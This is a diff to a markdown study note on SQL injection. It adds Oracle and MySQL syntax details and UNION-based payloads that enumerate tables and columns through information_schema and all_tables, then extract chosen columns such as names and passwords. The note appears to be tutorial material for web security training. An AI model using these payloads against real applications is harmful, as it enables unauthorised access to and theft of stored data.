@@ -155,7 +155,7 @@ With a **UNION** attack type you can find oud DB version:
 
 > *' UNION SELECT @@version--*
 
-Or as mentioned in [UNION_accacks](#sql-injection-union-attacks) you must find a valid string column like here in second position:
+Or as mentioned in [UNION accacks](#sql-injection-union-attacks) you must find a valid string column like here in second position:
 
 > *' UNION SELECT NULL, @@version--*
 
@@ -163,7 +163,7 @@ Or as mentioned in [UNION_accacks](#sql-injection-union-attacks) you must find a
 
 | Database type |	Query |
 | :--------: | :-------: |
-| Microsoft, MySQL |	SELECT @@version |
+| Microsoft, MySQL | SELECT @@version |
 | Oracle | SELECT * FROM v$version |
 | PostgreSQL | SELECT version() |
 
@@ -178,15 +178,58 @@ Standard Edition (64-bit) on Windows Server 2016 Standard 10.0 <X64> (Build 1439
 
 **Database-specific syntax**
 
-For Oracle DB every **SELECT** must specify a table to select from have its **FROM** so if you don't know the name of the table,
+- For Oracle DB every **SELECT** must specify a table to select from have its **FROM** so if you don't know the name of the table,
 you can used built-in one called **dual**. So the query for oracle would look like:
 
-> *' UNION SELECT BANNER FROM v$version--*
+> *' UNION SELECT 'abc','def' FROM dual--*
+
+> *' UNION SELECT BANNER FROM v$version--* or *' UNION SELECT *, NULL FROM v$version--*
 or of course:
 > *' UNION SELECT BANNER, NULL FROM v$version--*
 
 **BANNER** - is a keyword for information of DB in ORACLE
 
+- For MySQL comment is sent via **#** sign which is total analogue for OracleDB's **--**, which sometimes should be 
+changed in URL to **%23** so the browser won't clean it mistakenly, or use **--%20**. **%20** - sign for space.
+
+### Listing the contents of the database
+
+*Most DBs* except *Oracle* have the information schema which provides info about the DB. For example can be queried:
+
+> *SELECT * FROM information_schema.tables*
+
+having returned info about DB tables. Afterwards querying:
+
+> *SELECT * FROM information_schema.columns WHERE table_name = 'Users'*
+
+Returning info about columns of the table that Users that DB contains
+
+**Example:**
+
+This set of queries takes info about 2 specific columns (name and password) from DB:
+
+> *' UNION SELECT table_name, (NULL) FROM **information_schema.tables**--*
+
+**column_name** and **table_name** are reserved names for .self. 
+
+> *' UNION SELECT column_name, NULL FROM information_schema.columns WHERE table_name=specific_t_name--*
+
+To get to details of the table we specify what columns fo we take from the table:
+
+> *' UNION SELECT specific_column1, specific_column2 FROM specific_t_name--*
+
+For Oracle listing all the tables is done by:
+
+> *SELECT table_name,(NULL) FROM **all_tables***
+
+And column listing via querying:
+
+> *SELECT column_name FROM all_tab_columns WHERE table_name = specific_t_name*
+
 for more examples see cheat sheet: https://portswigger.net/web-security/sql-injection/cheat-sheet
 
-**Knowing information about DB we're now able to perform [UNION_attacks](#sql-injection-union-attacks)**
+**Knowing information about DB we're now able to perform [UNION attacks](#sql-injection-union-attacks)**
+
+
+
+[Approaching sql injections in Burp Suite](./use_cases_for_burp/#use-case-for-repeater-and-sql-injections)
